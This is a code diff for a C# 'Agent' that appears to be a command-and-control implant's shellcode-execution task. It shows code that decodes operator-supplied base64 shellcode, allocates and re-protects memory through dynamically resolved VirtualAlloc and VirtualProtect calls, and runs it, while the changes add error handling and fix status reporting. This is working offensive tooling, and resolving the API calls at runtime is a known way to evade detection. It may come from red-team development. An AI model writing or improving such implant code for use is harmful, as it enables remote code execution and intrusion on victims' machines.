@@ -55,11 +55,35 @@ namespace Agent
                 return;
             }
 
-            ShellcodeArgs args = JsonSerializer.Deserialize<ShellcodeArgs>(job.task.parameters);
-            if(args is null){
+            ShellcodeArgs? args;
+            try
+            {
+                args = JsonSerializer.Deserialize<ShellcodeArgs>(job.task.parameters);
+            }
+            catch (Exception e)
+            {
+                messageManager.AddTaskResponse(new TaskResponse()
+                {
+                    completed = true,
+                    user_output = $"Failed to parse arguments: {e.Message}",
+                    task_id = job.task.id,
+                    status = "error"
+                });
                 return;
             }
-            
+
+            if (args is null)
+            {
+                messageManager.AddTaskResponse(new TaskResponse()
+                {
+                    completed = true,
+                    user_output = "Invalid arguments.",
+                    task_id = job.task.id,
+                    status = "error"
+                });
+                return;
+            }
+
             if (!args.Validate())
             {
                 messageManager.AddTaskResponse(new TaskResponse()
@@ -67,13 +91,27 @@ namespace Agent
                     completed = true,
                     user_output = "Missing Shellcode Bytes",
                     task_id = job.task.id,
-                    status = "success"
+                    status = "error"
                 });
                 return;
             }
 
-
-            byte[] buffer = Convert.FromBase64String(args.asm);
+            byte[] buffer;
+            try
+            {
+                buffer = Convert.FromBase64String(args.asm);
+            }
+            catch (Exception e)
+            {
+                messageManager.AddTaskResponse(new TaskResponse()
+                {
+                    completed = true,
+                    user_output = $"Failed to decode Base64 bytes: {e.Message}",
+                    task_id = job.task.id,
+                    status = "error"
+                });
+                return;
+            }
             object[] vaParams = new object[] { IntPtr.Zero, (uint)buffer.Length, (uint)0x1000, (uint)0x04 };
             IntPtr bufAddr = Generic.InvokeFunc<IntPtr>(Resolver.GetFunc("va"), typeof(VADelegate), ref vaParams);
 
@@ -84,7 +122,7 @@ namespace Agent
                     completed = true,
                     user_output = $"err VirtualAlloc ({Marshal.GetLastPInvokeError()})",
                     task_id = job.task.id,
-                    status = "success"
+                    status = "error"
                 });
                 return;
             }
@@ -102,7 +140,7 @@ namespace Agent
                     completed = true,
                     user_output = $"err VirtualProtect ({Marshal.GetLastPInvokeError()})",
                     task_id = job.task.id,
-                    status = "success"
+                    status = "error"
                 });
                 return;
             }
@@ -112,12 +150,19 @@ namespace Agent
             try
             {
                 shellcodeDelegate.Invoke();
+                messageManager.AddTaskResponse(new TaskResponse()
+                {
+                    completed = true,
+                    user_output = "Execution completed.",
+                    task_id = job.task.id,
+                    status = "success"
+                });
             }
-            catch(Exception e)
+            catch (Exception e)
             {
                 messageManager.AddTaskResponse(new TaskResponse()
                 {
-                    completed = false,
+                    completed = true,
                     user_output = e.ToString(),
                     task_id = job.task.id,
                     status = "error"
